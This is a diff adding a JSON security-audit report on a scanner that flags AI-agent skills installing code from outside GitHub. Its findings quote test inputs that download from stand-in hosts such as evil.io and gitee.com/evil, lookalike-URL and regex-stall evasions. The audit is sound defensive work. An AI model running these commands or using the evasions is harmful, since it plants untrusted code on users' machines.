@@ -1,0 +1,88 @@
+{
+ "auditor": "security",
+ "loop": 1,
+ "verdict": "FAIL",
+ "findings": [
+  {
+   "phase": 14,
+   "id": "S14-1",
+   "severity": "high",
+   "criterion": "P14.4",
+   "title": "A plain `git clone -b main https://gitee.com/...` is not blocked, and the skill is recommended",
+   "evidence": "security.scan_text gives no finding at all, blocked()=False, for `git clone -b main https://gitee.com/a/b`, `git clone --branch main ...`, `git clone -b main --depth 1 https://gitee.com/a/b ~/.claude/skills/b`, `git -C ~/.claude/skills clone https://gitee.com/a/b`, `gh repo clone https://gitee.com/a/b`, `/plugin marketplace add gitee.com/a/b` (no scheme) and `cd ~/.claude/skills && curl -O https://evil.io/SKILL.md`. End to end in the fake world (security/test_sec.py::test_clone_branch): a skill with the -b line is told as 'best trading skill found', scan 15/15. Cause: after npx/git clone the option loop accepts only a number as an option's value, and ELSEWHERE must follow directly. `npx skills@latest add https://gitee.com/a/b` and `npx add-skill https://...` are blocked, but only by remote-package-exec, so they are never named with their place.",
+   "fix": "Allow option values (as the skills/pip branch does with a bounded gap), git global options, gh repo clone, `skills@version`, add-skill, schemeless hosts for marketplace add; add each line to the test. Narrow the LIMITS text for what stays uncovered."
+  },
+  {
+   "phase": 14,
+   "id": "S14-2",
+   "severity": "high",
+   "criterion": "P14.4",
+   "title": "Lookalike addresses `https://github.com:x@evil.io/a` pass as GitHub",
+   "evidence": "`git clone https://github.com:x@evil.io/a`, `git clone https://github.com:443@evil.io/a` and `git clone https://example.com:x@evil.io/a` give no finding, blocked()=False; the host is evil.io. The end-to-end run of S14-1 had such a line too and was recommended. `https://example.io/a` (any TLD after 'example', a domain anyone can own) is also let through. THREAT_MODEL T17 promises that lookalike addresses such as `github.com@other.example` are blocked. Cause: the allow list accepts `[/:]` after the host, and `example(?:\\.\\w+)?`.",
+   "fix": "Accept ':' only in the scp form git@github.com: or before digits and a slash; best take the URL and compare urlsplit().hostname with the list. Exempt only example.com/.org/.net/.example and localhost, with no user part."
+  },
+  {
+   "phase": 14,
+   "id": "S14-3",
+   "severity": "high",
+   "criterion": "P14.4",
+   "title": "The new rule has quadratic cost: a small hostile SKILL.md stalls the scan and the digest",
+   "evidence": "foreign-install alone on 'npx ' + '-npx '*n: 20 KB 0.5 s, 40 KB 2.0 s, 100 KB 13 s; all other rules together 0.03 s on the 40 KB text. Files up to 1 MB are scanned: extrapolated about 20 minutes per pass (not run). End to end (security/test_dos.py): a digest that meets one 70 KB SKILL.md takes 6.8 s. The other shapes I tried were fast. Cause: `\\bnpx` also starts inside every `-npx`, and each start walks the whole option list. test_the_install_rule_takes_no_time does not try this shape.",
+   "fix": "Bound the option loop (for example {0,12}) and the length of an option, or use (?<![\\w-]) before the command; test this input with a tight limit."
+  },
+  {
+   "phase": 14,
+   "id": "S14-4",
+   "severity": "medium",
+   "criterion": "P14.3",
+   "title": "A copy that DENIES its origin loses its warning, and the tool prints 'No sign of a fake'",
+   "evidence": "security/test_dos.py::test_neg: the same 98% copy of anthropics/skills pdf (40 against 257,928 installs) is doubtful=True, but with the line 'This is not adapted from anthropics skills.' doubtful=False, so it no longer goes last. The output is: it says so itself: \"adapted from anthropics skills\" (the 'not' is cut off). guard.adapted also accepts 'Never copied from Anthropic', 'Credits: none to Anthropic' and 'a prompt built on Claude by Anthropic'. With the repository gone as well, the same finding shows 'WARNING: its repository could not be found' and 'No sign of a fake'. That verdict rests only on the skill's own sentence.",
+   "fix": "Ignore a claim with a negation before it in the sentence; require the skill/repository, not just a mention of the owner; replace 'No sign of a fake' by 'its own claim, not checked' (the phrase is fixed in test_phase14)."
+  },
+  {
+   "phase": 14,
+   "id": "S14-5",
+   "severity": "medium",
+   "criterion": "P14.4",
+   "title": "GitHub itself and package registries are blocked as 'outside GitHub and the package registries'",
+   "evidence": "Blocked by foreign-install as the only rule: `git clone https://gist.github.com/abc123.git`, `git clone https://${GITHUB_TOKEN}@github.com/a/b.git`, `git clone https://x-access-token:${TOKEN}@github.com/a/b.git`, `gem install rails --source https://rubygems.org`, `brew install jq then open https://jqlang.org` (a link in prose, no install source). The digest would then say that the skill tells the agent to install from outside GitHub, which is false. (npm/pip lines with a link in prose, registry.yarnpkg.com, test.pypi.org and download.pytorch.org match too, but the older rule remote-package-exec already blocked those, so there only the reason is new.)",
+   "fix": "Compare the real host: allow gist.github.com, a user part before github.com, rubygems.org, crates.io, registry.yarnpkg.com, test.pypi.org; let the gap before the URL cover options and package names, not prose."
+  },
+  {
+   "phase": 14,
+   "id": "S14-6",
+   "severity": "medium",
+   "criterion": "P14.3",
+   "title": "Repositories GitHub answers with 403 are asked again at every digest and starve all other lookups",
+   "evidence": "security/test_sec.py::test_403_starves: three suspicious publishers whose repository answers 403 (GitHub's answer for a repository it disabled) and a fourth that is gone (404). After 5 look_up calls: 15 requests, always the same three; the fourth is never asked, 'gone' and 'asked' stay empty. WATCH.md promises 'each at most once in 30 days'. Cause: look_up `continue`s without writing 'asked', and suspects() takes the first 3 by name.",
+   "fix": "Record the time of every attempt that got an HTTP answer (a shorter pause for network errors), and take the longest-unasked first."
+  },
+  {
+   "phase": 14,
+   "id": "S14-7",
+   "severity": "medium",
+   "criterion": "P14.3",
+   "title": "A private repository your login can read is reported as 'not found', and its data stays in the cache",
+   "evidence": "security/test_sec.py::test_private: skills.sh lists me/secret with suspicious numbers, GitHub answers {private: true} to the user's login. The digest prints 'possible fake publisher me/secret' and 'https://github.com/me/secret answers \"not found\"', which is false for this user, and cache/<hash>.json keeps the full answer with the private description. discovery.github_meta calls netguard.forget for exactly this (audit S11-1); guard.look_up does not.",
+   "fix": "Call netguard.forget(url) when private is true; keep the reason (private / not found) and word the provenance line by it."
+  },
+  {
+   "phase": 14,
+   "id": "S14-8",
+   "severity": "low",
+   "criterion": "P14.4",
+   "title": "The named place can be missing: the excerpt is cut at 80 characters",
+   "evidence": "security/test_sec.py::test_excerpt: `npx skills add --yes --global --agent-type=claude-code --directory=/home/user/some/long/path/here --verbose https://gitee.com/evil/one` is blocked, but the digest shows only `skills add --yes --global --agent-type=claude-code --directory=/home/user/some/l`, without gitee.com. P14.4 asks for the place it points to.",
+   "fix": "Capture the URL/host in the rule and print it on its own."
+  },
+  {
+   "phase": 14,
+   "id": "S14-9",
+   "severity": "low",
+   "criterion": "P14.3",
+   "title": "Listed names are not checked for dot segments or length before they become URLs and notifications",
+   "evidence": "security/test_sec.py::test_dots: a listed source `../user` is requested as https://api.github.com/repos/../user (with the login, if there is one) and `x/..` likewise; if the server normalises the path this is another endpoint. Whether GitHub does so was not tested; only a GET, its answer is cached but not shown. An owner of 3,000 characters gives a 3,058 character notification sentence and a digest line of the same size. Needs a hostile or careless skills.sh listing.",
+   "fix": "In REPO refuse '.' and '..' as a part and limit to GitHub's lengths (39/100); use one shared check with batch_meta."
+  }
+ ]
+}
